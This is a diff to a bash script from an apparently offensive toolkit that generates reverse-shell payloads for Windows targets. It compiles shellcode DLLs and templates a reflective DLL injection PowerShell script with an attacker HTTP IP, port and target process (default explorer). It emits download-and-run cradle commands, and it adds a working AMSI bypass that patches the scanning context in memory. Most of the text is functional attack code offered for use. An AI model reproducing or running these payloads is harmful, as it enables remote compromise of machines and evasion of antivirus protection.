@@ -68,15 +68,16 @@ get_dll_shellcode_reverse_shell() {
     x86_64-w64-mingw32-gcc -shared $compilation_version -o "$target_output" run_windows_dll_shellcode.c
     generate_windows_download "$target_output" "$temp_dir_local\\$target_output"
     payload_file="$target_output"
+    payload_output=$target_output
 }
 
 get_msfrunner_reverse_shell() {
-    get_injection_reverse_shell
+    get_injection_reverse_shell "$1"
 }
 
 get_injection_reverse_shell() {
     if [[ ! -z $InjectionMethod ]] &&  [[ $InjectionMethod == "DllInjection" ]]; then
-        create_injection_payload_dll
+        create_injection_payload_dll "$1"
     else
         create_injection_payload_shellcode
     fi
@@ -97,17 +98,27 @@ get_reverse_shell_reflective_pe_injection() {
     if [[ ! -f Invoke-ReflectivePEInjection.ps1 ]]; then
         wget -q -O Invoke-ReflectivePEInjection.ps1 $url
     fi
-    cp $SCRIPTDIR/../ps1/reflective_dll_injection.ps1 .
     if [[ -z $payload_file ]]; then
         echo "Payload file not provided. Please set the payload_file variable before calling get_reverse_shell_reflective_pe_injection."
         return 1
     fi
-    sed -i -E "s/\{http_ip\}/$http_ip/g" reflective_dll_injection.ps1
-    sed -i -E "s/\{http_port\}/$http_port/g" reflective_dll_injection.ps1
-    sed -i -E "s/\{payload_file\}/$payload_file/g" reflective_dll_injection.ps1
-    output_cmd=$(generate_iwr_cradle "reflective_dll_injection.ps1")
-    echo "$output_cmd"
-    output_cmd=$(encode_powershell "$output_cmd")
+    if [[ -z $process_name ]]; then
+        process_name="explorer"
+        echo "Process name not provided. Using default: $process_name"
+    fi
+    local payload_file_local=$(escape_sed "$payload_file")
+    local payload_file_basename=$(basename "$payload_file")
+    payload_file_basename=$(echo "$payload_file_basename" | sed -E 's/\./_/g')
+    echo "payload_file_basename=$payload_file_basename"
+    local target_ps_file="reflective_dll_injection_${payload_file_basename}_${process_name}.ps1"
+    echo "target_ps_file=$target_ps_file"
+    cp $SCRIPTDIR/../ps1/reflective_dll_injection.ps1 $target_ps_file
+    sed -i -E "s/\{http_ip\}/$http_ip/g" $target_ps_file
+    sed -i -E "s/\{http_port\}/$http_port/g" $target_ps_file
+    sed -i -E "s/\{payload_file\}/$payload_file_local/g" $target_ps_file
+    sed -i -E "s/\{process_name\}/$process_name/g" $target_ps_file
+    output_cmd=$(generate_iwr_cradle "$target_ps_file")
+    #default not to encode powershell
     echo "$output_cmd"
     
 }
@@ -176,5 +187,11 @@ get_powershell_reflection_shellcode() {
     sed -i -E 's/\{payload\}/'"$payload"'/g' reflection_shellcode_runner.ps1
     output_cmd=$(generate_iwr_cradle "reflection_shellcode_runner.ps1")
     echo "$output_cmd"
+
+}
+
+get_amsi_bypass() {
+    echo "\$a=[Ref].Assembly.GetTypes();Foreach(\$b in \$a) {if (\$b.Name -like \"*iUtils\") {\$c=\$b}};\$d=\$c.GetFields('NonPublic,Static');Foreach(\$e in \$d) {if (\$e.Name -like \"*Context\") {\$f=\$e}};\$g=\$f.GetValue(\$null);[IntPtr]\$ptr=\$g;[Int32[]]\$buf = @(0);[System.Runtime.InteropServices.Marshal]::Copy(\$buf, 0, \$ptr, 1)" > bypass.txt
+    generate_iwr_cradle bypass.txt
 
 }
